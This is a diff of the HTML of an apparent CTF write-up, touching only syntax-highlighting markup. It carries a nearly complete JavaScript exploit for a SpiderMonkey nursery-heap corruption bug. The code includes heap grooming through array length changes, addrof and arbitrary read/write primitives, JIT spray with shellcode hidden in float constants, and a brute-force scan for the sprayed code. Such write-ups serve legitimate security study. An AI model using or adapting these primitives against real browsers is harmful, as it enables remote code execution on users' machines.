 </span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="nx">target_buf</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span>
 </span></span><span class="line"><span class="cl"><span class="p">}</span>
@@ -1162,11 +1162,11 @@
 <pre tabindex="0" class="chroma"><code class="language-javascript" data-lang="javascript"><span class="line"><span class="cl"><span class="cm">/* JIT Spray */</span>
 </span></span><span class="line"><span class="cl"><span class="c1">// Some ideas are taken from https://ret2.life/posts/corCTF-2021/#fn:2
 </span></span></span><span class="line"><span class="cl"><span class="c1">// Shellcode are inspired from https://ctftime.org/writeup/29915
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// This will be JITed later. These const will be stored in a r-x region after being JITed.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="kd">function</span> <span class="nx">sc</span><span class="p">()</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl"><span class="kd">function</span> <span class="nx">sc</span><span class="p">()</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">sc_marker</span> <span class="o">=</span> <span class="mf">5.40900888</span><span class="nx">e</span><span class="o">-</span><span class="mi">315</span><span class="p">;</span>      <span class="c1">// 0x41414141 in memory. Will be used during searching for the address of our const.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nx">SC1</span> <span class="o">=</span> <span class="o">-</span><span class="mf">6.827620262216015</span><span class="nx">e</span><span class="o">-</span><span class="mi">229</span>
+</span></span></span><span class="line"><span class="cl">    <span class="nx">SC1</span> <span class="o">=</span> <span class="o">-</span><span class="mf">6.827620262216015</span><span class="nx">e</span><span class="o">-</span><span class="mi">229</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">SC2</span> <span class="o">=</span> <span class="o">-</span><span class="mf">6.82852429045179</span><span class="nx">e</span><span class="o">-</span><span class="mi">229</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">SC3</span> <span class="o">=</span> <span class="o">-</span><span class="mf">6.82831220543336</span><span class="nx">e</span><span class="o">-</span><span class="mi">229</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">SC4</span> <span class="o">=</span> <span class="o">-</span><span class="mf">6.828527040799766</span><span class="nx">e</span><span class="o">-</span><span class="mi">229</span>
@@ -1188,7 +1188,7 @@
 </span></code></pre></td>
 <td class="lntd">
 <pre tabindex="0" class="chroma"><code class="language-javascript" data-lang="javascript"><span class="line"><span class="cl"><span class="c1">// Execute sc 0x1000 to make it got JITed
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="k">for</span> <span class="p">(</span><span class="nx">i</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span> <span class="nx">i</span> <span class="o">&lt;</span> <span class="mh">0x1000</span><span class="p">;</span> <span class="nx">i</span><span class="o">++</span><span class="p">)</span> <span class="nx">sc</span><span class="p">();</span>
+</span></span></span><span class="line"><span class="cl"><span class="k">for</span> <span class="p">(</span><span class="nx">i</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span> <span class="nx">i</span> <span class="o">&lt;</span> <span class="mh">0x1000</span><span class="p">;</span> <span class="nx">i</span><span class="o">++</span><span class="p">)</span> <span class="nx">sc</span><span class="p">();</span>
 </span></span></code></pre></td></tr></table>
 </div>
 </div><p>Now, we can move to our next step after it got jitted.</p>
@@ -1201,7 +1201,7 @@
 </span></code></pre></td>
 <td class="lntd">
 <pre tabindex="0" class="chroma"><code class="language-javascript" data-lang="javascript"><span class="line"><span class="cl"><span class="c1">// Get the function address
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="nx">sc_addr</span> <span class="o">=</span> <span class="nx">addrof</span><span class="p">(</span><span class="nx">sc</span><span class="p">)</span>
+</span></span></span><span class="line"><span class="cl"><span class="nx">sc_addr</span> <span class="o">=</span> <span class="nx">addrof</span><span class="p">(</span><span class="nx">sc</span><span class="p">)</span>
 </span></span></code></pre></td></tr></table>
 </div>
 </div><p>After running that line, we will know get the address of function <code>sc</code>. Now, let&rsquo;s inspect it in gdb.</p>
@@ -1270,7 +1270,7 @@
 </span></code></pre></td>
 <td class="lntd">
 <pre tabindex="0" class="chroma"><code class="language-javascript" data-lang="javascript"><span class="line"><span class="cl"><span class="c1">// Brute force per byte until we found our magic string (0x41414141)
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="k">for</span> <span class="p">(</span><span class="kd">var</span> <span class="nx">i</span> <span class="o">=</span> <span class="mi">200</span><span class="nx">n</span><span class="p">;</span> <span class="nx">i</span> <span class="o">&lt;=</span> <span class="mi">132777</span><span class="nx">n</span><span class="p">;</span> <span class="nx">i</span><span class="o">++</span><span class="p">)</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl"><span class="k">for</span> <span class="p">(</span><span class="kd">var</span> <span class="nx">i</span> <span class="o">=</span> <span class="mi">200</span><span class="nx">n</span><span class="p">;</span> <span class="nx">i</span> <span class="o">&lt;=</span> <span class="mi">132777</span><span class="nx">n</span><span class="p">;</span> <span class="nx">i</span><span class="o">++</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">print</span><span class="p">(</span><span class="nx">i</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">sc_start</span> <span class="o">=</span> <span class="nx">doubleAddBigInt</span><span class="p">(</span><span class="nx">code_addr</span><span class="p">,</span> <span class="nx">i</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">check</span> <span class="o">=</span> <span class="nx">read</span><span class="p">(</span><span class="nx">sc_start</span><span class="p">)</span>
@@ -1589,40 +1589,40 @@
 </span></span><span class="line"><span class="cl"><span class="c1">// NOTES:
 </span></span></span><span class="line"><span class="cl"><span class="c1">// - The size that I choose is based on trial-and-error inspecting the GDB
 </span></span></span><span class="line"><span class="cl"><span class="c1">// - Funny, but adding multiple line of comments also affect the nursery heap chunk layout. So I use inline comment to make sure my payload is working lol.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="nx">a</span> <span class="o">=</span> <span class="k">new</span> <span class="nb">Array</span><span class="p">(</span><span class="mh">0x7e</span><span class="p">)</span> <span class="c1">// This will initialize a-chunk inside the Nursery Heap. position_ (Nursery heap pointer to the first unallocated chunk) is still correct
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="nx">b</span> <span class="o">=</span> <span class="k">new</span> <span class="nb">Array</span><span class="p">(</span><span class="mh">0x50</span><span class="p">)</span> <span class="c1">// This will add a new chunk (b-chunk) after the a-chunk position_ is still correct
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="nx">a</span><span class="p">.</span><span class="nx">length</span> <span class="o">=</span> <span class="mi">0</span> <span class="c1">// This will trigger reallocateBuffer (which is the bug). After this, the position_ is corrupted, where it is now pointing to around the middle of a-chunk
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="nx">b</span><span class="p">.</span><span class="nx">fill</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span> <span class="c1">// Fill b to increase the array b total element count, so that later we can write a value to any of b array elements.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="nx">c</span> <span class="o">=</span> <span class="k">new</span> <span class="nb">Array</span><span class="p">(</span><span class="mh">0x50</span><span class="p">)</span> <span class="c1">// This will add a new chunk (c-chunk), which overlap a-chunk &amp; b-chunk. position_ will point to around b-chunk
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="nx">c</span><span class="p">.</span><span class="nx">length</span> <span class="o">=</span> <span class="mh">0x10</span> <span class="c1">// This will trigger reallocateBuffer (which is the bug). After this, the position_ is corrupted, where it is now pointing to around the middle of b-chunk, specifically in the area of b-chunk array elements.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="nx">d</span> <span class="o">=</span> <span class="k">new</span> <span class="nb">Array</span><span class="p">(</span><span class="mh">0x20</span><span class="p">)</span> <span class="c1">// This will add a new chunk (d-chunk), which overlap b-chunk. Now, this d array metadata is actually overlapping with the b array elements. Hence, with b, we can overwrite the metadata stored for array d.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="nx">d</span><span class="p">.</span><span class="nx">fill</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span> <span class="c1">// Fill d to increase the array d total element count.
+</span></span></span><span class="line"><span class="cl"><span class="nx">a</span> <span class="o">=</span> <span class="k">new</span> <span class="nb">Array</span><span class="p">(</span><span class="mh">0x7e</span><span class="p">)</span> <span class="c1">// This will initialize a-chunk inside the Nursery Heap. position_ (Nursery heap pointer to the first unallocated chunk) is still correct
+</span></span></span><span class="line"><span class="cl"><span class="nx">b</span> <span class="o">=</span> <span class="k">new</span> <span class="nb">Array</span><span class="p">(</span><span class="mh">0x50</span><span class="p">)</span> <span class="c1">// This will add a new chunk (b-chunk) after the a-chunk position_ is still correct
+</span></span></span><span class="line"><span class="cl"><span class="nx">a</span><span class="p">.</span><span class="nx">length</span> <span class="o">=</span> <span class="mi">0</span> <span class="c1">// This will trigger reallocateBuffer (which is the bug). After this, the position_ is corrupted, where it is now pointing to around the middle of a-chunk
+</span></span></span><span class="line"><span class="cl"><span class="nx">b</span><span class="p">.</span><span class="nx">fill</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span> <span class="c1">// Fill b to increase the array b total element count, so that later we can write a value to any of b array elements.
+</span></span></span><span class="line"><span class="cl"><span class="nx">c</span> <span class="o">=</span> <span class="k">new</span> <span class="nb">Array</span><span class="p">(</span><span class="mh">0x50</span><span class="p">)</span> <span class="c1">// This will add a new chunk (c-chunk), which overlap a-chunk &amp; b-chunk. position_ will point to around b-chunk
+</span></span></span><span class="line"><span class="cl"><span class="nx">c</span><span class="p">.</span><span class="nx">length</span> <span class="o">=</span> <span class="mh">0x10</span> <span class="c1">// This will trigger reallocateBuffer (which is the bug). After this, the position_ is corrupted, where it is now pointing to around the middle of b-chunk, specifically in the area of b-chunk array elements.
+</span></span></span><span class="line"><span class="cl"><span class="nx">d</span> <span class="o">=</span> <span class="k">new</span> <span class="nb">Array</span><span class="p">(</span><span class="mh">0x20</span><span class="p">)</span> <span class="c1">// This will add a new chunk (d-chunk), which overlap b-chunk. Now, this d array metadata is actually overlapping with the b array elements. Hence, with b, we can overwrite the metadata stored for array d.
+</span></span></span><span class="line"><span class="cl"><span class="nx">d</span><span class="p">.</span><span class="nx">fill</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span> <span class="c1">// Fill d to increase the array d total element count.
 </span></span></span><span class="line"><span class="cl"><span class="c1">// Assign 3 properties to d. This will be used during crafting addrof method
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="nx">d</span><span class="p">.</span><span class="nx">x</span> <span class="o">=</span> <span class="mf">2.4303</span><span class="nx">e</span><span class="o">-</span><span class="mi">320</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl"><span class="nx">d</span><span class="p">.</span><span class="nx">x</span> <span class="o">=</span> <span class="mf">2.4303</span><span class="nx">e</span><span class="o">-</span><span class="mi">320</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl"><span class="nx">d</span><span class="p">.</span><span class="nx">y</span> <span class="o">=</span> <span class="mf">2.4303</span><span class="nx">e</span><span class="o">-</span><span class="mi">320</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl"><span class="nx">d</span><span class="p">.</span><span class="nx">z</span> <span class="o">=</span> <span class="mf">2.4303</span><span class="nx">e</span><span class="o">-</span><span class="mi">320</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="cm">/* Initializing helper method for casting purposes */</span>
 </span></span><span class="line"><span class="cl"><span class="c1">// Converter taken from https://org.anize.rs/corCTF-2021/pwn/outfoxed
 </span></span></span><span class="line"><span class="cl"><span class="c1">// This will help us to convert between BigInt and Double easily
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="kd">let</span> <span class="nx">converter</span> <span class="o">=</span> <span class="k">new</span> <span class="nx">ArrayBuffer</span><span class="p">(</span><span class="mi">8</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl"><span class="kd">let</span> <span class="nx">converter</span> <span class="o">=</span> <span class="k">new</span> <span class="nx">ArrayBuffer</span><span class="p">(</span><span class="mi">8</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl"><span class="kd">let</span> <span class="nx">u64view</span> <span class="o">=</span> <span class="k">new</span> <span class="nx">BigUint64Array</span><span class="p">(</span><span class="nx">converter</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl"><span class="kd">let</span> <span class="nx">f64view</span> <span class="o">=</span> <span class="k">new</span> <span class="nx">Float64Array</span><span class="p">(</span><span class="nx">converter</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// Bit-cast an uint64_t to a float64
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="kd">function</span> <span class="nx">i2d</span><span class="p">(</span><span class="nx">x</span><span class="p">)</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl"><span class="kd">function</span> <span class="nx">i2d</span><span class="p">(</span><span class="nx">x</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">u64view</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span> <span class="o">=</span> <span class="nx">x</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="nx">f64view</span><span class="p">[</span><span class="mi">0</span><span class="p">];</span>
 </span></span><span class="line"><span class="cl"><span class="p">}</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// Bit-cast a float64 to an uint64_t
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="kd">function</span> <span class="nx">d2i</span><span class="p">(</span><span class="nx">x</span><span class="p">)</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl"><span class="kd">function</span> <span class="nx">d2i</span><span class="p">(</span><span class="nx">x</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">f64view</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span> <span class="o">=</span> <span class="nx">x</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="nx">u64view</span><span class="p">[</span><span class="mi">0</span><span class="p">];</span>
 </span></span><span class="line"><span class="cl"><span class="p">}</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// Add double with BigInt. Return Double
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="kd">function</span> <span class="nx">doubleAddBigInt</span><span class="p">(</span><span class="nx">x</span><span class="p">,</span> <span class="nx">y</span><span class="p">)</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl"><span class="kd">function</span> <span class="nx">doubleAddBigInt</span><span class="p">(</span><span class="nx">x</span><span class="p">,</span> <span class="nx">y</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="nx">i2d</span><span class="p">(</span><span class="nx">d2i</span><span class="p">(</span><span class="nx">x</span><span class="p">)</span> <span class="o">+</span> <span class="nx">y</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl"><span class="p">}</span>
 </span></span><span class="line"><span class="cl">
@@ -1630,21 +1630,21 @@
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="cm">/* Building function to perform read &amp; write */</span>
 </span></span><span class="line"><span class="cl"><span class="c1">// Some ideas are taken from https://webcache.googleusercontent.com/search?q=cache:ySfo3rNPA2kJ:https://labs.f-secure.com/blog/exploiting-cve-2019-17026-a-firefox-jit-bug/
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="nx">d</span><span class="p">.</span><span class="nx">x</span> <span class="o">=</span> <span class="mf">0.0</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl"><span class="nx">d</span><span class="p">.</span><span class="nx">y</span> <span class="o">=</span> <span class="mf">0.0</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl"><span class="nx">d</span><span class="p">.</span><span class="nx">z</span> <span class="o">=</span> <span class="mf">0.0</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl"><span class="c1">// Return given object address
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="kd">function</span> <span class="nx">addrof</span><span class="p">(</span><span class="nx">o</span><span class="p">)</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl"><span class="kd">function</span> <span class="nx">addrof</span><span class="p">(</span><span class="nx">o</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">    <span class="c1">// The purpose of this logic is given an object, we want to get the address of it. Logic:
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="c1">// - First, we will store the original pointer of the object d properties
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="c1">// - Then, we will set the given object to d.y
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="c1">// - Instead of reading the stored value inside d.y, what we want to read is only the 6-LSB (bytes, not bits)
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="c1">//   So, the trick is we will try to read d.x+6 (shift the current object d properties pointer by 6)
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="c1">// - Now, the new d.x 8-bytes will consist of |d.y+5|d.y+4|d.y+3|d.y+2|d.y+1|d.y|d.x+8|d.x+7|
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="c1">// - After that, convert it to BigInt, and then shift it by 2-bytes, so that we get the true address without tag.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="c1">// - Revert the pointer and return the Double representation of the object address.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nx">original</span> <span class="o">=</span> <span class="nx">b</span><span class="p">[</span><span class="mi">27</span><span class="p">]</span>
+</span></span></span><span class="line"><span class="cl">    <span class="c1">// - First, we will store the original pointer of the object d properties
+</span></span></span><span class="line"><span class="cl">    <span class="c1">// - Then, we will set the given object to d.y
+</span></span></span><span class="line"><span class="cl">    <span class="c1">// - Instead of reading the stored value inside d.y, what we want to read is only the 6-LSB (bytes, not bits)
+</span></span></span><span class="line"><span class="cl">    <span class="c1">//   So, the trick is we will try to read d.x+6 (shift the current object d properties pointer by 6)
+</span></span></span><span class="line"><span class="cl">    <span class="c1">// - Now, the new d.x 8-bytes will consist of |d.y+5|d.y+4|d.y+3|d.y+2|d.y+1|d.y|d.x+8|d.x+7|
+</span></span></span><span class="line"><span class="cl">    <span class="c1">// - After that, convert it to BigInt, and then shift it by 2-bytes, so that we get the true address without tag.
+</span></span></span><span class="line"><span class="cl">    <span class="c1">// - Revert the pointer and return the Double representation of the object address.
+</span></span></span><span class="line"><span class="cl">    <span class="nx">original</span> <span class="o">=</span> <span class="nx">b</span><span class="p">[</span><span class="mi">27</span><span class="p">]</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">d</span><span class="p">.</span><span class="nx">y</span> <span class="o">=</span> <span class="nx">o</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">b</span><span class="p">[</span><span class="mi">27</span><span class="p">]</span> <span class="o">=</span> <span class="nx">doubleAddBigInt</span><span class="p">(</span><span class="nx">b</span><span class="p">[</span><span class="mi">27</span><span class="p">],</span> <span class="mh">0x6</span><span class="nx">n</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">result</span> <span class="o">=</span> <span class="nx">i2d</span><span class="p">(</span><span class="nx">d2i</span><span class="p">(</span><span class="nx">d</span><span class="p">.</span><span class="nx">x</span><span class="p">)</span> <span class="o">&gt;&gt;</span> <span class="mi">16</span><span class="nx">n</span><span class="p">)</span>
@@ -1653,12 +1653,12 @@
 </span></span><span class="line"><span class="cl"><span class="p">}</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// Write value (double) to the given address (double)
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="kd">function</span> <span class="nx">write</span><span class="p">(</span><span class="nx">dbl_addr</span><span class="p">,</span> <span class="nx">dbl_val</span><span class="p">)</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl"><span class="kd">function</span> <span class="nx">write</span><span class="p">(</span><span class="nx">dbl_addr</span><span class="p">,</span> <span class="nx">dbl_val</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">    <span class="c1">// General logic:
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="c1">// - Overwrite the object d properties pointter to the given address.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="c1">// - Now, d.x will point to the given address.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="c1">// - Assign d.x value, which mean now the given address contains our given value.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nx">original</span> <span class="o">=</span> <span class="nx">b</span><span class="p">[</span><span class="mi">27</span><span class="p">];</span>
+</span></span></span><span class="line"><span class="cl">    <span class="c1">// - Overwrite the object d properties pointter to the given address.
+</span></span></span><span class="line"><span class="cl">    <span class="c1">// - Now, d.x will point to the given address.
+</span></span></span><span class="line"><span class="cl">    <span class="c1">// - Assign d.x value, which mean now the given address contains our given value.
+</span></span></span><span class="line"><span class="cl">    <span class="nx">original</span> <span class="o">=</span> <span class="nx">b</span><span class="p">[</span><span class="mi">27</span><span class="p">];</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">b</span><span class="p">[</span><span class="mi">27</span><span class="p">]</span> <span class="o">=</span> <span class="nx">dbl_addr</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">d</span><span class="p">.</span><span class="nx">x</span> <span class="o">=</span> <span class="nx">dbl_val</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">b</span><span class="p">[</span><span class="mi">27</span><span class="p">]</span> <span class="o">=</span> <span class="nx">original</span><span class="p">;</span>
@@ -1666,10 +1666,10 @@
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="nx">target_buf</span> <span class="o">=</span> <span class="k">new</span> <span class="nx">Float64Array</span><span class="p">(</span><span class="mi">1</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl"><span class="nx">target_buf</span><span class="p">.</span><span class="nx">fill</span><span class="p">(</span><span class="mf">2.4303</span><span class="nx">e</span><span class="o">-</span><span class="mi">320</span><span class="p">)</span> <span class="c1">// Just to set the array element count
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="nx">data_ptr</span> <span class="o">=</span> <span class="nx">doubleAddBigInt</span><span class="p">(</span><span class="nx">addrof</span><span class="p">(</span><span class="nx">target_buf</span><span class="p">),</span> <span class="mh">0x30</span><span class="nx">n</span><span class="p">)</span>
+</span></span></span><span class="line"><span class="cl"><span class="nx">data_ptr</span> <span class="o">=</span> <span class="nx">doubleAddBigInt</span><span class="p">(</span><span class="nx">addrof</span><span class="p">(</span><span class="nx">target_buf</span><span class="p">),</span> <span class="mh">0x30</span><span class="nx">n</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// Given an address in Double form, read &amp; return the address stored value as double
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="kd">function</span> <span class="nx">read</span><span class="p">(</span><span class="nx">dbl_addr</span><span class="p">)</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl"><span class="kd">function</span> <span class="nx">read</span><span class="p">(</span><span class="nx">dbl_addr</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">write</span><span class="p">(</span><span class="nx">data_ptr</span><span class="p">,</span> <span class="nx">dbl_addr</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="nx">target_buf</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span>
 </span></span><span class="line"><span class="cl"><span class="p">}</span>
@@ -1677,11 +1677,11 @@
 </span></span><span class="line"><span class="cl"><span class="cm">/* JIT Spray */</span>
 </span></span><span class="line"><span class="cl"><span class="c1">// Some ideas are taken from https://ret2.life/posts/corCTF-2021/#fn:2
 </span></span></span><span class="line"><span class="cl"><span class="c1">// Shellcode are inspired from https://ctftime.org/writeup/29915
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// This will be JITed later. These const will be stored in a r-x region after being JITed.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="kd">function</span> <span class="nx">sc</span><span class="p">()</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl"><span class="kd">function</span> <span class="nx">sc</span><span class="p">()</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">sc_marker</span> <span class="o">=</span> <span class="mf">5.40900888</span><span class="nx">e</span><span class="o">-</span><span class="mi">315</span><span class="p">;</span>      <span class="c1">// 0x41414141 in memory. Will be used during searching for the address of our const.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nx">SC1</span> <span class="o">=</span> <span class="o">-</span><span class="mf">6.827620262216015</span><span class="nx">e</span><span class="o">-</span><span class="mi">229</span>
+</span></span></span><span class="line"><span class="cl">    <span class="nx">SC1</span> <span class="o">=</span> <span class="o">-</span><span class="mf">6.827620262216015</span><span class="nx">e</span><span class="o">-</span><span class="mi">229</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">SC2</span> <span class="o">=</span> <span class="o">-</span><span class="mf">6.82852429045179</span><span class="nx">e</span><span class="o">-</span><span class="mi">229</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">SC3</span> <span class="o">=</span> <span class="o">-</span><span class="mf">6.82831220543336</span><span class="nx">e</span><span class="o">-</span><span class="mi">229</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">SC4</span> <span class="o">=</span> <span class="o">-</span><span class="mf">6.828527040799766</span><span class="nx">e</span><span class="o">-</span><span class="mi">229</span>
@@ -1694,18 +1694,18 @@
 </span></span><span class="line"><span class="cl"><span class="p">}</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// Execute sc 0x1000 to make it got JITed
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="k">for</span> <span class="p">(</span><span class="nx">i</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span> <span class="nx">i</span> <span class="o">&lt;</span> <span class="mh">0x1000</span><span class="p">;</span> <span class="nx">i</span><span class="o">++</span><span class="p">)</span> <span class="nx">sc</span><span class="p">();</span>
+</span></span></span><span class="line"><span class="cl"><span class="k">for</span> <span class="p">(</span><span class="nx">i</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span> <span class="nx">i</span> <span class="o">&lt;</span> <span class="mh">0x1000</span><span class="p">;</span> <span class="nx">i</span><span class="o">++</span><span class="p">)</span> <span class="nx">sc</span><span class="p">();</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// Get the function address
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="nx">sc_addr</span> <span class="o">=</span> <span class="nx">addrof</span><span class="p">(</span><span class="nx">sc</span><span class="p">)</span>
+</span></span></span><span class="line"><span class="cl"><span class="nx">sc_addr</span> <span class="o">=</span> <span class="nx">addrof</span><span class="p">(</span><span class="nx">sc</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// Inspecting via gdb, we found that sc_addr + 0x28 contains pointer to JIT area
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="nx">jit_info</span> <span class="o">=</span> <span class="nx">doubleAddBigInt</span><span class="p">(</span><span class="nx">sc_addr</span><span class="p">,</span> <span class="mh">0x28</span><span class="nx">n</span><span class="p">)</span>
+</span></span></span><span class="line"><span class="cl"><span class="nx">jit_info</span> <span class="o">=</span> <span class="nx">doubleAddBigInt</span><span class="p">(</span><span class="nx">sc_addr</span><span class="p">,</span> <span class="mh">0x28</span><span class="nx">n</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl"><span class="nx">jit_addr</span> <span class="o">=</span> <span class="nx">read</span><span class="p">(</span><span class="nx">jit_info</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl"><span class="nx">code_addr</span> <span class="o">=</span> <span class="nx">read</span><span class="p">(</span><span class="nx">jit_addr</span><span class="p">)</span> <span class="c1">// Now we have the address of the JIT area
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// Brute force per byte until we found our magic string (0x41414141)
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="k">for</span> <span class="p">(</span><span class="kd">var</span> <span class="nx">i</span> <span class="o">=</span> <span class="mi">200</span><span class="nx">n</span><span class="p">;</span> <span class="nx">i</span> <span class="o">&lt;=</span> <span class="mi">132777</span><span class="nx">n</span><span class="p">;</span> <span class="nx">i</span><span class="o">++</span><span class="p">)</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl"><span class="k">for</span> <span class="p">(</span><span class="kd">var</span> <span class="nx">i</span> <span class="o">=</span> <span class="mi">200</span><span class="nx">n</span><span class="p">;</span> <span class="nx">i</span> <span class="o">&lt;=</span> <span class="mi">132777</span><span class="nx">n</span><span class="p">;</span> <span class="nx">i</span><span class="o">++</span><span class="p">)</span> <span class="p">{</span>
